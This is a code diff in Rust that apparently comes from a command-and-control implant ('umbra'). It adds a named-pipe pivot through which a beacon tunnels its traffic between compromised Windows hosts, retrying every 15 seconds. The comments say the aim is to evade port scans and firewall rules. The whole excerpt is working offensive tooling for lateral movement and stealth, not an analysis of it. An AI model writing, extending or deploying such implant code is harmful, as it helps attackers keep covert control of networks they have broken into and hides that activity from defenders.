@@ -1474,6 +1474,45 @@ fn peer_link(ctx: &Context, args: &Value) -> Outcome {
                 .with("host", upk::s(&host))
                 .with("port", upk::u(port))
         }
+        // A pivot whose client half is a named pipe: the listener created
+        // `\\.\pipe\<name>` on this host and the beacon dials it.  No port
+        // is opened, so there is nothing for a scan of the host to find and no
+        // rule for a firewall to match.
+        "pipe" => {
+            let name = args.str_or("name", "");
+            if name.is_empty() {
+                return Outcome::err(1, "p2p pipe requires args.name");
+            }
+            match crate::pipe::pipe_path(&name) {
+                Ok(path) => {
+                    if !cfg!(windows) {
+                        // The report is the feature: saying "opened" on a host
+                        // that has no pipe object namespace is the failure this
+                        // arm exists to avoid.
+                        return Outcome::err(1, format!("{path}: {}", crate::pipe::UNSUPPORTED));
+                    }
+                    let pipe_for_thread = name.clone();
+                    thread::spawn(move || loop {
+                        let result = crate::tunnel::connect_pipe(
+                            &pipe_for_thread,
+                            &context.psk,
+                            &context.agent_id,
+                            context.verbose,
+                        );
+                        if context.verbose {
+                            if let Err(e) = result {
+                                eprintln!("[umbra] pipe pivot failed: {e}");
+                            }
+                        }
+                        thread::sleep(Duration::from_secs(15));
+                    });
+                    Outcome::ok(format!("p2p pipe {path} opened\n").into_bytes())
+                        .with("pipe", upk::s(&path))
+                        .with("kind", upk::s("pipe"))
+                }
+                Err(e) => Outcome::err(1, e),
+            }
+        }
         other => Outcome::err(1, format!("unknown p2p action {other:?}")),
     }
 }
